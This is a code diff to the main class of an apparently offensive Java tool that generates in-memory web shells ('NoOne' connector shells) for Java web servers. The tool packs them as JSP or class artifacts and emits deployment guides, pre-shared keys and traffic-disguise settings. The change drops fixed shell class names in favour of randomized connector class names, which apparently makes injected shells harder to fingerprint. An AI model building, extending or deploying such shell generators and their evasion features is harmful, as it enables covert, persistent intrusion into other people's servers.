@@ -13,7 +13,6 @@ import com.reajason.javaweb.memshell.config.ShellConfig;
 import com.reajason.javaweb.packer.JarPacker;
 import com.reajason.javaweb.packer.Packer;
 import com.reajason.javaweb.packer.PackerCategory;
-import com.reajason.javaweb.packer.PackerSupport;
 import com.reajason.javaweb.packer.Packers;
 
 import java.io.ByteArrayOutputStream;
@@ -121,20 +120,16 @@ public class Main {
         int targetJreVersion = 44 + targetJdk;
 
         String urlPattern = normalizeUrlPattern(req.component, req.urlPattern);
-        String baseClassName;
+        String customShellClassName = null;
         if (req.className != null && !req.className.trim().isEmpty()) {
             String trimmedClass = req.className.trim();
             if (!trimmedClass.matches("^[A-Za-z_$][A-Za-z0-9_$]*(\\.[A-Za-z_$][A-Za-z0-9_$]*)*$")) {
                 throw new IllegalArgumentException("invalid class_name: must be a valid Java FQCN");
             }
-            baseClassName = trimmedClass;
-        } else {
-            baseClassName = deterministicClassName(req.container, componentType);
+            customShellClassName = trimmedClass;
         }
-        String connectorClassName = baseClassName + "Connector";
-        String injectorClassName = baseClassName + "Injector";
-        if (packerImplementation != null && packerImplementation.requiresSpringExpressionPackage()
-                && !PackerSupport.isSpringExpressionClassName(injectorClassName)) {
+        String injectorClassName = null;
+        if (packerImplementation != null && packerImplementation.requiresSpringExpressionPackage()) {
             injectorClassName = packerImplementation.generateSpringExpressionClassName();
         }
         String injectorHelperClassName = valueOrEmpty(req.injectorHelperClassName).trim();
@@ -206,15 +201,18 @@ public class Main {
         ShellConfig config = shellBuilder.build();
 
         InjectorConfig.InjectorConfigBuilder injectorBuilder = InjectorConfig.builder()
-                .shellClassName(connectorClassName)
-                .injectorClassName(injectorClassName)
                 .urlPattern(urlPattern)
                 .staticInitialize(req.staticInitialize != null && req.staticInitialize.booleanValue());
+        if (customShellClassName != null) injectorBuilder.shellClassName(customShellClassName);
+        if (injectorClassName != null) injectorBuilder.injectorClassName(injectorClassName);
         if (injectorHelperClassName != null) injectorBuilder.injectorHelperClassName(injectorHelperClassName);
         InjectorConfig injectorConfig = injectorBuilder.build();
 
         NoOneConnectorToolConfig toolConfig = new NoOneConnectorToolConfig();
-        toolConfig.setShellClassName(connectorClassName);
+        if (customShellClassName != null) {
+            toolConfig.setShellClassName(customShellClassName);
+        }
+        toolConfig.setConnectorClassName(ClassNameRandomizer.sampleConnectorClassName());
         toolConfig.setPskHex(req.pskHex.toLowerCase(Locale.ROOT));
         toolConfig.setTrafficMode(trafficMode);
         toolConfig.setTrafficName(trafficName);
@@ -290,7 +288,7 @@ public class Main {
             resp.trafficProfileHash = valueOrEmpty(req.trafficProfile.hash);
         }
 
-        resp.artifacts.add(buildArtifact(baseClassName, result, packer));
+        resp.artifacts.add(buildArtifact(result, packer));
 
         resp.deployGuide = buildDeployGuide(req, componentType, targetJdk, packer, urlPattern, trafficMode, trafficName, trafficValue, result);
         resp.rollbackGuide = buildRollbackGuide(req, componentType, packer, result);
@@ -345,7 +343,7 @@ public class Main {
         }
     }
 
-    private static CliResponse.Artifact buildArtifact(String baseClassName, MemShellResult result,
+    private static CliResponse.Artifact buildArtifact(MemShellResult result,
                                                       String packer) throws Exception {
         if ("class".equals(packer)) {
             byte[] injectorBytes = result.getInjectorBytes();
@@ -360,7 +358,7 @@ public class Main {
         Packer implementation = PackerRegistry.getInstance().get(packer);
         String payload = PackerRegistry.getInstance().pack(packer, result);
         PackerKind kind = classifyPacker(packer, implementation);
-        String base = simpleName(baseClassName);
+        String base = artifactBaseName(result.getShellClassName());
         switch (kind) {
             case JSP:
                 return textArtifact(base + ".jsp", payload);
@@ -1069,16 +1067,13 @@ public class Main {
         return max;
     }
 
-    private static String deterministicClassName(String container, String componentType) {
-        String c = capitalize(container.replace("_", ""));
-        return "com.noone.gen.NoOne" + c + componentType;
-    }
-
-    private static String capitalize(String s) {
-        if (s == null || s.isEmpty()) {
-            return "";
+    private static String artifactBaseName(String fqcn) {
+        String name = simpleName(fqcn);
+        int lambdaIdx = name.indexOf("$Proxy0$$Lambda$");
+        if (lambdaIdx > 0) {
+            return name.substring(0, lambdaIdx);
         }
-        return Character.toUpperCase(s.charAt(0)) + s.substring(1);
+        return name;
     }
 
     private static String simpleName(String fqcn) {
